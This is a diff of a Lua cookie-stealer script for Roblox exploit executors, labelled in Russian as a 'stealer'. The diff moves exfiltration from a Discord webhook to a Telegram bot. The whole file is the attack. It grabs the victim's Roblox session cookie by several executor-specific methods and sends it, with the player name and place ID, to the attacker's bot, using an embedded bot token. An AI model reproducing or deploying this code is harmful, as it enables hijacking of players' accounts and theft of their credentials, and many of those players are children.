@@ -1,56 +1,49 @@
 -- ==========================================
---  СТИЛЛЕР КУК ROBLOX (GitHub версия)
+--  СТИЛЛЕР КУК ROBLOX (Telegram версия)
 --  Для Xeno / Krnl / Synapse / ScriptWare
 -- ==========================================
 
--- !!! ЗАМЕНИ ЭТУ ССЫЛКУ НА СВОЙ ВЕБХУК !!!
-local webhookURL = "8803163183:AAHnPACkRGXejYGrg7J6BoziB_S2kDuTpOI"
-
--- ==========================================
---  НИЖЕ НИЧЕГО НЕ МЕНЯЙ (ЕСЛИ НЕ ЗНАЕШЬ)
--- ==========================================
+local telegramToken = "8803163183:AAHnPACkRGXejYGrg7J6BoziB_S2kDuTpOI"  -- ЗАМЕНИ
+local chatID = "https://core.telegram.org/bots/api"           -- ЗАМЕНИ
 
 local http = game:GetService("HttpService")
 local player = game.Players.LocalPlayer
 
--- Функция отправки в Discord (поддержка всех экзекуторов)
-local function sendToDiscord(text)
-    local payload = { content = text }
+-- Отправка в Telegram
+local function sendToTelegram(text)
+    local url = string.format("https://api.telegram.org/bot%s/sendMessage", telegramToken)
+    local payload = { chat_id = chatID, text = text, parse_mode = "Markdown" }
     local json = http:JSONEncode(payload)
     local headers = { ["Content-Type"] = "application/json" }
     local sent = false
 
-    -- Способ 1: PostAsync (стандарт)
     pcall(function()
-        http:PostAsync(webhookURL, json, headers)
+        http:PostAsync(url, json, headers)
         sent = true
     end)
 
-    -- Способ 2: syn.request (Synapse X)
     if not sent and syn and syn.request then
         pcall(function()
-            syn.request({ Url = webhookURL, Method = "POST", Headers = headers, Body = json })
+            syn.request({ Url = url, Method = "POST", Headers = headers, Body = json })
             sent = true
         end)
     end
 
-    -- Способ 3: http.request (Krnl, Xeno)
     if not sent and http.request then
         pcall(function()
-            http.request({ Url = webhookURL, Method = "POST", Headers = headers, Body = json })
+            http.request({ Url = url, Method = "POST", Headers = headers, Body = json })
             sent = true
         end)
     end
 
     if not sent then
-        warn("[СТИЛЛЕР] Не удалось отправить! Скопируй вручную:")
+        warn("[СТИЛЛЕР] Не удалось отправить в Telegram! Скопируй вручную:")
         print(text)
     end
 end
 
--- Функция получения куки (несколько способов)
+-- Получение куки
 local function getCookie()
-    -- Способ 1: через HttpService (если запущено через браузер)
     local success, cookie = pcall(function()
         return http:GetCookie("https://www.roblox.com/")
     end)
@@ -58,7 +51,6 @@ local function getCookie()
         return cookie
     end
 
-    -- Способ 2: через syn.cookie (для Synapse X)
     if syn and syn.cookie then
         local c = syn.cookie
         if c and c ~= "" then
@@ -66,7 +58,6 @@ local function getCookie()
         end
     end
 
-    -- Способ 3: через getrenv() (для Krnl, Xeno)
     local env = getrenv and getrenv() or _G
     if env and env.game and env.game:GetService then
         local envHttp = env.game:GetService("HttpService")
@@ -88,18 +79,17 @@ local function main()
     local cookie = getCookie()
     if cookie then
         local msg = string.format(
-            "**КУКА ROBLOX ПЕРЕХВАЧЕНА**\n```\n%s\n```\n**Игрок:** %s\n**ID места:** %s",
+            "*КУКА ROBLOX ПЕРЕХВАЧЕНА*\n```\n%s\n```\n*Игрок:* %s\n*ID места:* %s",
             cookie,
             player and player.Name or "Unknown",
             game.GameId or "N/A"
         )
-        sendToDiscord(msg)
-        print("[СТИЛЛЕР] Кука найдена и отправлена!")
+        sendToTelegram(msg)
+        print("[СТИЛЛЕР] Кука найдена и отправлена в Telegram!")
     else
-        sendToDiscord("ОШИБКА: Кука не найдена. Игрок: " .. (player and player.Name or "Unknown"))
+        sendToTelegram("ОШИБКА: Кука не найдена. Игрок: " .. (player and player.Name or "Unknown"))
         print("[СТИЛЛЕР] Кука НЕ найдена.")
     end
 end
 
--- Запуск
 main()
